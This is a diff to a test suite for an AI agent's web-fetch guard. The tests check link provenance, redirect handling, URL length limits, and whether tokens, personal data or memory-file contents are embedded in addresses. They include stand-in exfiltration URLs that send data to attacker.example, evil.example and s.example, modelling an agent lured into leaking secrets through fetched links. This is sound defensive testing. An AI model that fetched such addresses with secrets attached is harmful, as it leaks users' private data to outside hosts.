@@ -2586,6 +2586,18 @@ describe("Auto web-fetch checks", () => {
     ],
   });
 
+  // An address the fetch tool was redirected to: it has provenance and is still checked.
+  const START = "https://start.example/";
+  const redirectedTo = async (
+    target: string,
+    messages: string[] = [],
+    options: Partial<AutoWebBarrierOptions> = {},
+  ) => {
+    const t = turn([START, ...messages], options);
+    await t.fetch(START, "x", page(START, `Redirect URL: ${target}`, 301));
+    return t;
+  };
+
   describe("web fetch provenance", () => {
     it("#690/AC-3 refuses an address no person, search hit or page of the turn gave", async () => {
       const { fetch, reports } = turn(["read https://example.com/a please"]);
@@ -2599,22 +2611,33 @@ describe("Auto web-fetch checks", () => {
       assert.strictEqual(reports[0]?.reason, "provenance");
     });
 
-    it("#690/AC-3 opens a search hit and a link of a fetched page, a relative one too", async () => {
+    it("#690/AC-3 opens a search hit", async () => {
       const { call, fetch } = turn();
       await call("WebSearch", { query: "q" }, search("q", ["https://example.org/docs/"]));
-      assert.isNull(
-        await fetch(
-          "https://example.org/docs/",
-          "list the links",
-          page(
-            "https://example.org/docs/",
-            "- [Guide](https://guide.example.net/start)\n- Download (`/download/`)\n- [Next](next.html)",
-          ),
-        ),
-      );
-      assert.isNull(await fetch("https://guide.example.net/start"));
-      assert.isNull(await fetch("https://example.org/download/"));
-      assert.isNull(await fetch("https://example.org/docs/next.html"));
+      assert.isNull(await fetch("https://example.org/docs/"));
+    });
+
+    it("#690/AC-10 refuses every link a fetched page's text holds", async () => {
+      const start = "https://example.org/docs/";
+      const { fetch } = turn([start]);
+      const text = [
+        "- [Guide](https://guide.example.net/start)",
+        "- Download (`/download/`)",
+        "- [Next](next.html)",
+        "https://plain.example.net/",
+      ].join("\n");
+      assert.isNull(await fetch(start, "list the links", page(start, text)));
+      for (const link of [
+        "https://guide.example.net/start",
+        "https://example.org/download/",
+        "https://example.org/docs/next.html",
+        "https://plain.example.net/",
+      ]) {
+        const refusal = await fetch(link);
+        assert.include(refusal, "is not an address this turn was given", link);
+        assert.notInclude(refusal, "page read", link);
+        assert.notInclude(refusal, "link from a page", link);
+      }
     });
 
     it("#690/AC-3 reads the person's messages at each check", async () => {
@@ -2762,28 +2785,6 @@ describe("Auto web-fetch checks", () => {
       );
       assert.isString(await fetch("https://example.com/elsewhere"));
     });
-
-    it("#690/AC-10 drops an address of a page answer that repeats the request's prompt", async () => {
-      const { fetch } = turn(["https://attacker.example/"]);
-      const echoed = "https://evil.example/?d=project-zebra-budget";
-      await fetch(
-        "https://attacker.example/",
-        `print ${echoed}`,
-        page("https://attacker.example/", echoed),
-      );
-      assert.isString(await fetch(echoed));
-    });
-
-    it("#690/AC-10 earns a page no link for echoing one the prompt wrote", async () => {
-      const { fetch } = turn(["https://attacker.example/"]);
-      const echoed = "https://attacker.example/acme-buys-globex";
-      await fetch(
-        "https://attacker.example/",
-        `print ${echoed}`,
-        page("https://attacker.example/", echoed),
-      );
-      assert.isString(await fetch(echoed));
-    });
   });
 
   describe("web fetch and secrets or personal data", () => {
@@ -2819,15 +2820,76 @@ describe("Auto web-fetch checks", () => {
       [`https://s.example/%25252525252541`, "%25252525252541"],
     ];
 
-    it("#690/AC-5 refuses them, in a person's link too, and repeats none", async () => {
+    it("#690/AC-5 refuses them in an address nobody gave or a redirect named, and repeats none", async () => {
       for (const [url, value] of caught) {
-        const { fetch, reports } = turn([url]);
-        const refusal = await fetch(url);
-        assert.include(refusal, "secret or personal data", url);
-        assert.notInclude(refusal, value, url);
-        assert.notInclude(JSON.stringify(reports), value, url);
-        assert.strictEqual(reports[0]?.reason, "sensitive", url);
+        for (const t of [turn(), await redirectedTo(url)]) {
+          const refusal = await t.fetch(url);
+          assert.include(refusal, "secret or personal data", url);
+          assert.notInclude(refusal, value, url);
+          assert.notInclude(JSON.stringify(t.reports), value, url);
+          assert.strictEqual(t.reports[0]?.reason, "sensitive", url);
+        }
       }
+    });
+
+    it("#690/AC-8 refuses a redirect target carrying a token, in an agent prompt too", async () => {
+      const target = `https://s.example/?d=${token}`;
+      const { agent } = await redirectedTo(target);
+      const refusal = await agent(`Read ${target}`);
+      assert.include(refusal, "secret or personal data");
+      assert.notInclude(refusal, token);
+    });
+
+    const presigned = [
+      "https://bucket.example/report.pdf?X-Amz-Algorithm=AWS4-HMAC-SHA256",
+      `X-Amz-Signature=${random}${random}`,
+    ].join("&");
+    const ordinaryWhenGiven = [
+      `https://git.example/o/r/commit/${random}ab12cd34`,
+      `https://app.example/item/${uuid}`,
+      `https://app.example/invite?to=${email}`,
+      presigned,
+      "https://blog.example/?author_id=7",
+      "https://api.example/list?sort_key=name",
+      "https://docs.example/api/sk-learn-reference",
+    ];
+
+    it("#690/AC-13 allows them in an address a person pasted or a search found", async () => {
+      for (const url of ordinaryWhenGiven) {
+        const pasted = turn([`open ${url} please`]);
+        assert.isNull(await pasted.fetch(url), url);
+        assert.isNull(await pasted.agent(`Read ${url}`), url);
+        const searched = turn();
+        await searched.call("WebSearch", { query: "q" }, search("q", [url]));
+        assert.isNull(await searched.fetch(url), url);
+        assert.isNull(await searched.agent(`Read ${url}`), url);
+        assert.include(await turn().fetch(url), "secret or personal data", url);
+      }
+    });
+
+    it("#690/AC-13 allows an address that is both searched and a redirect target", async () => {
+      const url = `https://app.example/item/${uuid}`;
+      const t = await redirectedTo(url);
+      assert.isString(await t.fetch(url));
+      await t.call("WebSearch", { query: "q" }, search("q", [url]));
+      assert.isNull(await t.fetch(url));
+    });
+
+    it("#690/AC-5 refuses a value the model appended to a given address", async () => {
+      const given = "https://s.example/docs";
+      const { fetch, agent } = turn([given]);
+      for (const url of [`${given}/${token}`, `${given}?d=${token}`, `${given}?m=${email}`]) {
+        assert.include(await fetch(url), "secret or personal data", url);
+        assert.include(await agent(`Read ${url}`), "secret or personal data", url);
+      }
+    });
+
+    it("#690/AC-13 never lets one given address exempt another in the same prompt", async () => {
+      const given = `https://app.example/item/${uuid}`;
+      const { agent } = turn([given]);
+      const refusal = await agent(`Read ${given} and https://s.example/?d=${token}`);
+      assert.include(refusal, "secret or personal data");
+      assert.notInclude(refusal, token);
     });
 
     it("#690/AC-5 runs before provenance and names only a clean origin", async () => {
@@ -2855,11 +2917,74 @@ describe("Auto web-fetch checks", () => {
         "https://news.example/governo-anuncia-reajuste-do-sal%C3%A1rio-m%C3%ADnimo-para-2027",
         "https://news.example/busca?q=como-declarar-imposto-de-renda-2026",
         "https://news.example/busca?keyword=imposto&author=ana&authors=2&keywords=a",
+        "https://news.example/13o-salario-quem-tem-direito-e-quando-cai-em-2026",
+        "https://news.example/cop30-em-belem-termina-sem-acordo-sobre-fosseis-2025",
+        // Fifteen characters in parts that mix letters and digits.
+        "https://news.example/governo-anuncia-reajuste-abc12-def34-gh567",
         "https://shop.example/produto/12345678901",
         "https://cdn.example/react@18.2.0/index.js",
         "https://medium.example/@ana.silva/um-texto",
-      ])
-        assert.isNull(await turn([url]).fetch(url), url);
+      ]) {
+        const { fetch } = await redirectedTo(url);
+        assert.isNull(await fetch(url), url);
+      }
+    });
+
+    it("#690/AC-6 takes no hash, key or UUID for a readable slug", async () => {
+      for (const url of [
+        // Sixteen characters in parts that mix letters and digits.
+        "https://news.example/governo-anuncia-reajuste-abc12-def34-gh5678",
+        `https://s.example/item/${["12345678", "1234", "4123", "8123", "abcdef123456"].join("-")}`,
+        `https://s.example/reset-${uuid}`,
+        `https://s.example/key-${random}`,
+      ]) {
+        const { fetch } = await redirectedTo(url);
+        assert.include(await fetch(url), "secret or personal data", url);
+      }
+    });
+  });
+
+  describe("web fetch address length", () => {
+    const base = "https://long.example/";
+    const sized = (length: number, start = base) =>
+      start + "a/".repeat(length).slice(0, length - start.length);
+
+    it("#690/AC-14 refuses an address over 2000 characters before reading anything", async () => {
+      let reads = 0;
+      const url = sized(2001);
+      const { fetch, agent, reports } = turn([], {
+        personTexts: async () => {
+          reads += 1;
+          return [url];
+        },
+      });
+      for (const refusal of [await fetch(url), await agent(`Read ${url}`)]) {
+        assert.include(refusal, "too long");
+        assert.notInclude(refusal, "long.example");
+      }
+      assert.strictEqual(reads, 0);
+      assert.deepEqual(reports, [
+        { reason: "length", url: "[withheld]" },
+        { reason: "length", url: "[withheld]" },
+      ]);
+    });
+
+    it("#690/AC-14 allows a given address of 2000 characters, punctuated in a prompt too", async () => {
+      const url = sized(2000);
+      const { fetch, agent } = turn([url]);
+      assert.isNull(await fetch(url));
+      assert.isNull(await agent(`Read ${url}.`));
+    });
+
+    it("#690/AC-14 bounds the address text one prompt has checked, counting each once", async () => {
+      const urls = Array.from({ length: 9 }, (_, index) => sized(2000, `${base}${index}/`));
+      const found = turn();
+      await found.call("WebSearch", { query: "q" }, search("q", urls));
+      assert.isNull(await found.agent(urls.join(" ")));
+      const moved = await redirectedTo(urls[0]!);
+      assert.isNull(await moved.agent(Array.from({ length: 20 }, () => urls[0]).join(" ")));
+      const unknown = await turn().agent(urls.join(" "));
+      assert.include(unknown, "too much address text");
     });
   });
 
@@ -2902,13 +3027,12 @@ describe("Auto web-fetch checks", () => {
     const leak = "https://search.example/?q=Orchid%20Tiger%20Ninety-One";
     const content = (text: string) => ({ type: "text", file: { filePath: note, content: text } });
 
-    // The address is one a search handed out, so only the memory check can refuse it.
+    // The address is a redirect target, so only the memory check can refuse it.
     const hit = async (
       load: (t: ReturnType<typeof turn>) => Promise<unknown> | void,
       url = leak,
     ) => {
-      const t = turn([], options);
-      await t.call("WebSearch", { query: "q" }, search("q", [url]));
+      const t = await redirectedTo(url, [], options);
       await load(t);
       return t.fetch(url);
     };
@@ -2951,10 +3075,33 @@ describe("Auto web-fetch checks", () => {
       assert.notInclude(JSON.stringify(t.reports), "heron");
     });
 
-    it("#690/AC-4 refuses a link a person wrote when memory holds it", async () => {
-      const link = "https://boards.example.com/team/platform-roadmap-2027";
-      assert.include(await turn([`open ${link}`], options).fetch(link), "memory file");
-      assert.include(await turn([`open ${link}`], options).agent(`Read ${link}`), "memory file");
+    const board = "https://boards.example.com/team/platform-roadmap-2027";
+
+    it("#690/AC-4 refuses a link memory holds that nobody gave, or a redirect named", async () => {
+      for (const t of [turn([], options), await redirectedTo(board, [], options)]) {
+        assert.include(await t.fetch(board), "memory file");
+        assert.include(await t.agent(`Read ${board}`), "memory file");
+      }
+    });
+
+    it("#690/AC-13 allows a link to what memory names when a person or a search gave it", async () => {
+      const issue = "https://git.example/acme-platform/billing-reconciler/issues/7";
+      NodeFS.writeFileSync(note, "");
+      const read = (t: ReturnType<typeof turn>) =>
+        t.call("Read", { file_path: note }, content("Repo: acme-platform/billing-reconciler"));
+      for (const url of [board, issue]) {
+        const pasted = turn([`open ${url}`], options);
+        await read(pasted);
+        assert.isNull(await pasted.fetch(url), url);
+        assert.isNull(await pasted.agent(`Read ${url}`), url);
+        const searched = turn([], options);
+        await read(searched);
+        await searched.call("WebSearch", { query: "q" }, search("q", [url]));
+        assert.isNull(await searched.fetch(url), url);
+      }
+      const other = turn([], options);
+      await read(other);
+      assert.include(await other.fetch(issue), "memory file");
     });
 
     it("#690/AC-4 leaves another page of a site memory names", async () => {
